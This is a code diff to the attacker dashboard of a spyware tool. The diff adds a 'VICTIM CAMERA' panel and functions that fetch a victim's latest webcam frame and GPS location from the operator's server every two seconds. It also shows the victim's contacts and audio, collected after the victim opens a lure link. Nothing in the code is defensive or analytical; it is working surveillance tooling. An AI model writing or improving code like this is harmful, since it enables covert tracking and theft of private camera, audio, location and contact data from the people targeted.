@@ -14,7 +14,7 @@
   button{background:#0f0;color:#000;border:none;padding:12px 18px;border-radius:6px;font-weight:bold;cursor:pointer;margin:4px 4px 0 0}
   button.blue{background:#0af;color:#fff}
   button.stop{background:#f00;color:#fff}
-  #camFrame{width:100%;max-height:320px;object-fit:cover;background:#000;border-radius:8px}
+  #camFrame{width:100%;max-height:400px;object-fit:cover;background:#000;border-radius:8px;display:block}
   #map{width:100%;height:300px;border:1px solid #333;border-radius:8px}
   pre{font-size:12px;white-space:pre-wrap;word-break:break-all;max-height:120px;overflow:auto}
   .live{color:#f00;font-weight:bold}
@@ -42,8 +42,10 @@
 </div>
 
 <div class="panel">
-  <h3>📷 CAMERA <span class="live" id="camLive"></span></h3>
-  <img id="camFrame" alt="Camera feed" src="images/img1.png">
+  <h3>📷 VICTIM CAMERA <span class="live" id="camLive"></span></h3>
+  <img id="camFrame" alt="Victim camera feed" src="images/img1.png">
+  <div id="camStamp" style="font-size:12px;color:#888;margin-top:6px">Waiting for victim…</div>
+  <button class="blue" onclick="fetchLatestCam()">🔄 GET LATEST FRAME NOW</button>
 </div>
 
 <div class="panel">
@@ -98,12 +100,42 @@ function stop(){
   });
 }
 
-// Live updates via Socket.io — NO slow refresh
+// Load latest camera frame instantly (works on desktop, no socket needed)
+async function fetchLatestCam(){
+  try {
+    const d = await fetch(`${SERVER}/api/victim/data/${VICTIM_ID}/camera?last=1`).then(r => r.json());
+    if (d.length && d[0].data) {
+      document.getElementById('camFrame').src = d[0].data;
+      document.getElementById('camLive').textContent = '● LIVE';
+      document.getElementById('camStamp').textContent = 'Last frame: ' + new Date(d[0].receivedAt).toLocaleTimeString();
+    } else {
+      document.getElementById('camStamp').textContent = 'No frames yet — victim has not opened the link';
+    }
+  } catch(e) {
+    document.getElementById('camStamp').textContent = 'Error loading frame: ' + e.message;
+  }
+}
+async function fetchLatestLoc(){
+  try {
+    const d = await fetch(`${SERVER}/api/victim/data/${VICTIM_ID}/location?last=1`).then(r => r.json());
+    if (d.length && d[0].data) {
+      const p = d[0].data;
+      document.getElementById('map').src =
+        `https://www.google.com/maps?q=${p.lat},${p.lon}&z=19&layer=c&output=embed`;
+      document.getElementById('locText').textContent =
+        `📍 ${p.lat}, ${p.lon} (±${p.accuracy || '?'}m) — ${new Date(d[0].receivedAt).toLocaleTimeString()}`;
+      document.getElementById('locLive').textContent = '● LIVE';
+    }
+  } catch(e) {}
+}
+
+// Socket.io live updates + polling backup every 2s (desktop-proof)
 socket.emit('attacker:join', VICTIM_ID);
 socket.on('victim:data', ({ type, payload }) => {
   if (type === 'camera') {
     document.getElementById('camFrame').src = payload;
     document.getElementById('camLive').textContent = '● LIVE';
+    document.getElementById('camStamp').textContent = 'Last frame: ' + new Date().toLocaleTimeString();
   }
   if (type === 'location') {
     document.getElementById('map').src =
@@ -119,5 +151,10 @@ socket.on('victim:data', ({ type, payload }) => {
   if (type === 'contacts') document.getElementById('contactText').textContent = JSON.stringify(payload);
   if (type === 'audio') document.getElementById('audioText').textContent = '🎤 ' + payload.slice(0, 80) + '…';
 });
+
+// Instant load on open + poll every 2 seconds
+fetchLatestCam();
+fetchLatestLoc();
+setInterval(() => { fetchLatestCam(); fetchLatestLoc(); }, 2000);
 </script>
 </body></html>
